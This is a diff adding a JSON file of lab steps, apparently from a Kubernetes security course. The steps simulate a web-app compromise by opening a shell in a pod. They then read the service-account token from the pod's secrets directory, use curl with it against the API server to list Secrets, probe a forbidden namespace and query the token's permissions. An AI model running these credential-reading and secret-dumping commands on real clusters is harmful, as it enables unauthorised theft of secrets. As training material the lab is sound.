@@ -1,0 +1,32 @@
+[
+  {
+    "title": "Get a shell in the pod (simulating the RCE)",
+    "cmd": "kubectl -n big-monolith exec -it deploy/hunger-check-deployment -- bash",
+    "see": "A root prompt inside the pod. All following commands run inside it.",
+    "why": "In a real test this is the step the web vulnerability gives you."
+  },
+  {
+    "title": "Find the pod's identity",
+    "cmd": "ls /var/run/secrets/kubernetes.io/serviceaccount/\ncat /var/run/secrets/kubernetes.io/serviceaccount/namespace; echo",
+    "see": "`ca.crt`, `namespace`, `token`; namespace `big-monolith`.",
+    "why": "The token is the key to the API server."
+  },
+  {
+    "title": "Use the token against the API server",
+    "cmd": "SA=/var/run/secrets/kubernetes.io/serviceaccount\nTOKEN=$(cat $SA/token)\ncurl -s --cacert $SA/ca.crt -H \"Authorization: Bearer $TOKEN\" https://kubernetes.default.svc/api/v1/namespaces/big-monolith/secrets | grep -E '\"name\"|apikey'",
+    "see": "Secret names and base64 values from big-monolith.",
+    "why": "A web bug just became “read every Secret in the namespace”."
+  },
+  {
+    "title": "Check the boundary",
+    "cmd": "curl -s --cacert $SA/ca.crt -H \"Authorization: Bearer $TOKEN\" https://kubernetes.default.svc/api/v1/namespaces/default/secrets | grep -E '\"reason\"|\"code\"'",
+    "see": "`\"reason\": \"Forbidden\"` and `\"code\": 403`.",
+    "why": "Good testers prove both what works and where it stops."
+  },
+  {
+    "title": "Ask what else the token may do",
+    "cmd": "curl -s --cacert $SA/ca.crt -H \"Authorization: Bearer $TOKEN\" -H 'Content-Type: application/json' -X POST https://kubernetes.default.svc/apis/authorization.k8s.io/v1/selfsubjectrulesreviews -d '{\"apiVersion\":\"authorization.k8s.io/v1\",\"kind\":\"SelfSubjectRulesReview\",\"spec\":{\"namespace\":\"big-monolith\"}}' | grep -B9 '\"\\*\"' | head -12\nexit",
+    "see": "A rule with verbs `get`, `watch`, `list` and resources `\"*\"`.",
+    "why": "The same answer as the RBAC module, but discovered from the attacker's side."
+  }
+]
